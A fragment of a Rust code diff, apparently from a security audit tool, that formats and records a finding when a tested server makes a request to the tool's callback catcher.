+                                hit.path, hit.method, hit.remote_addr
+                            )
+                        } else {
+                            format!(
+                                "The server made a {} request for {} to the callback catcher from {}.",
+                                hit.method, hit.path, hit.remote_addr
+                            )
+                        },
+                        traffic_ids: Vec::new(),
+                    },
+                );
                 issue.finding_id = persist(ctx, &issue);
                 on_event(AuditEvent::Issue {
                     issue: Box::new(issue.clone()),
